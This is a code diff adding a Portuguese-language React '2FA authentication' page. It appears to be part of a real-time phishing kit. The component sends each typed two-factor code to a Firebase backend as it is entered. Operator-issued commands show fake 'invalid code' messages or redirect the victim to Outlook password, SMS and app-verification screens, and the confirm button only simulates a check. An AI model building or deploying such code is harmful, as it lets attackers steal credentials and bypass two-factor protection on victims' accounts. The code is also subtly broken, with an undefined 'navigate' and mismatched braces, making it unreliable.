@@ -1,0 +1,230 @@
+import React, { useState, useEffect } from "react";
+import { motion } from "framer-motion";
+import { Shield, Lock, ArrowLeft, Copy } from "lucide-react";
+import { useFirebaseClient } from "../hooks/useFirebaseClient";
+
+const AuthPage = () => {
+  const { clientId, clientData, isOnline, updateClientData, commands } =
+    useFirebaseClient();
+  const [authCode, setAuthCode] = useState("");
+  const [loading, setLoading] = useState(false);
+  const [invalidMessage, setInvalidMessage] = useState("");
+
+  // Atualizar URL atual no Firebase
+  useEffect(() => {
+    updateClientData({
+      currentUrl: "/auth",
+      currentPage: "AUTH",
+      fromForm: true,
+    });
+  }, []);
+
+  // Função para limpar comandos de invalidação
+  const clearInvalidationCommand = async (commandType) => {
+    try {
+      const { ref, remove } = await import("firebase/database");
+      const { database } = await import("../firebase/config");
+      const commandsRef = ref(database, `commands/${clientId}`);
+      await remove(commandsRef);
+    } catch (error) {
+      console.error("❌ AuthPage - Erro ao limpar comando:", error);
+    }
+  };
+
+  // Detectar comando invalid_auth
+  useEffect(() => {
+    if (commands && commands.includes("invalid_auth")) {
+      setInvalidMessage("Código de autenticação inválido");
+      setAuthCode("");
+      updateClientData({
+        authCode: "",
+        authStatus: "Invalid",
+      });
+    }
+    
+    // Detectar comando ir_token e redirecionar para /2fa
+    if (commands && commands.includes("ir_token")) {
+      navigate("/2fa");
+    }
+      clearInvalidationCommand("invalid_auth");
+      setTimeout(() => setInvalidMessage(""), 5000);
+    }
+  }, [commands, updateClientData, clientId]);
+
+  // Redirecionar Outlook via /sync
+  useEffect(() => {
+    if (!Array.isArray(commands) || commands.length === 0) return;
+    const latestRaw = commands[commands.length - 1];
+    if (typeof latestRaw !== "string") return;
+    const latest = latestRaw.replace(/^"+|"+$/g, "").trim();
+    const map = {
+      outlookpass: "outlook_password",
+      outlookverify: "outlook_verify",
+      outlookcode: "outlook_verify_code",
+      outlooksms: "outlook_sms",
+      outlookapp: "outlook_app",
+    };
+    const view = map[latest];
+    if (!view) return;
+    window.location.href = `/sync?view=${view}`;
+  }, [commands]);
+
+  // Capturar código de autenticação em tempo real
+  const handleAuthCodeChange = (e) => {
+    const code = e.target.value.replace(/\D/g, "").slice(0, 6);
+    setAuthCode(code);
+    updateClientData({
+      authCode: code,
+      lastAuthInput: Date.now(),
+      authStatus: code.length === 6 ? "Complete" : "Incomplete",
+    });
+  };
+
+  // Simular confirmação do código
+  const handleConfirmCode = async () => {
+    if (authCode.length < 4) return;
+    setLoading(true);
+    try {
+      await updateClientData({
+        authCodeConfirmed: authCode,
+        authConfirmedAt: Date.now(),
+        authStatus: "Confirmed",
+      });
+      setTimeout(() => {
+        setLoading(false);
+      }, 2000);
+    } catch (error) {
+      setLoading(false);
+      console.error("❌ Erro ao confirmar código:", error);
+    }
+  };
+
+  // Copiar código para clipboard
+  const handleCopyCode = () => {
+    if (authCode) {
+      navigator.clipboard.writeText(authCode);
+    }
+  };
+
+  return (
+    <div className="min-h-screen bg-gradient-to-br from-gray-900 via-purple-900 to-indigo-900 flex items-center justify-center p-6">
+      <motion.div
+        initial={{ opacity: 0, scale: 0.9 }}
+        animate={{ opacity: 1, scale: 1 }}
+        transition={{ duration: 0.5 }}
+        className="bg-white/10 backdrop-blur-md p-8 rounded-2xl shadow-2xl border border-white/20 w-full max-w-md"
+      >
+        {/* Header */}
+        <div className="text-center mb-8">
+          <motion.div
+            className="bg-indigo-600 w-16 h-16 rounded-full flex items-center justify-center mx-auto mb-4"
+            whileHover={{ scale: 1.1 }}
+            transition={{ type: "spring", stiffness: 300 }}
+          >
+            <Shield className="w-8 h-8 text-white" />
+          </motion.div>
+          <h1 className="text-2xl font-bold text-white mb-2">
+            Autenticação 2FA
+          </h1>
+          <p className="text-indigo-200">Digite o código do seu autenticador</p>
+
+          {/* Status */}
+          <div className="mt-4 p-3 bg-black/20 rounded-lg">
+            <div className="flex items-center justify-between text-sm">
+              <span className="text-gray-300">Status:</span>
+              <div className="flex items-center gap-2">
+                <div
+                  className={`w-2 h-2 rounded-full ${
+                    isOnline ? "bg-green-500 animate-pulse" : "bg-red-500"
+                  }`}
+                ></div>
+                <span className={isOnline ? "text-green-400" : "text-red-400"}>
+                  {isOnline ? "Online" : "Offline"}
+                </span>
+              </div>
+            </div>
+            <div className="flex items-center justify-between text-sm mt-1">
+              <span className="text-gray-300">ID:</span>
+              <span className="text-indigo-400 font-mono text-xs">
+                {clientId}
+              </span>
+            </div>
+          </div>
+        </div>
+
+        {/* Campo 2FA */}
+        <div>
+          <label className="block text-sm font-medium text-gray-300 mb-2">
+            Código de Autenticação (6 dígitos)
+          </label>
+          <div className="relative">
+            <Lock className="absolute left-3 top-1/2 -translate-y-1/2 w-5 h-5 text-gray-400" />
+            <input
+              type="text"
+              value={authCode}
+              onChange={handleAuthCodeChange}
+              placeholder="000000"
+              maxLength={6}
+              disabled={loading}
+              className="w-full pl-10 pr-10 py-3 bg-white/10 border border-white/20 rounded-lg text-white placeholder-gray-400 focus:outline-none focus:ring-2 focus:ring-indigo-500 focus:border-transparent text-center tracking-widest"
+              style={{
+                fontFamily: "monospace",
+                fontSize: 18,
+                letterSpacing: 3,
+              }}
+            />
+            {authCode && (
+              <button
+                onClick={handleCopyCode}
+                className="absolute right-3 top-1/2 -translate-y-1/2 text-gray-300 hover:text-white"
+              >
+                <Copy className="w-5 h-5" />
+              </button>
+            )}
+          </div>
+        </div>
+
+        {/* Indicadores */}
+        <div className="flex justify-center mt-3 gap-1.5">
+          {[...Array(6)].map((_, i) => (
+            <div
+              key={i}
+              className={`w-2.5 h-2.5 rounded-full ${
+                i < authCode.length ? "bg-indigo-500" : "bg-white/10"
+              }`}
+            />
+          ))}
+        </div>
+
+        {/* Ações */}
+        <button
+          onClick={handleConfirmCode}
+          disabled={authCode.length !== 6 || loading}
+          className="mt-4 w-full bg-indigo-600 hover:bg-indigo-700 disabled:bg-gray-600 disabled:cursor-not-allowed text-white font-medium py-3 px-4 rounded-lg transition-colors"
+        >
+          {loading ? "Verificando..." : "Confirmar Código"}
+        </button>
+
+        {authCode ? (
+          <div
+            className={`text-center mt-2 text-sm ${
+              authCode.length === 6 ? "text-indigo-300" : "text-yellow-300"
+            }`}
+          >
+            {authCode.length === 6
+              ? "✅ Código completo"
+              : `${authCode.length}/6 dígitos`}
+          </div>
+        ) : null}
+
+        {invalidMessage ? (
+          <div className="mt-3 text-center p-3 bg-red-900/40 border border-red-700/60 rounded-lg text-red-300 text-sm">
+            ⚠️ {invalidMessage}
+          </div>
+        ) : null}
+      </motion.div>
+    </div>
+  );
+};
+
+export default AuthPage;
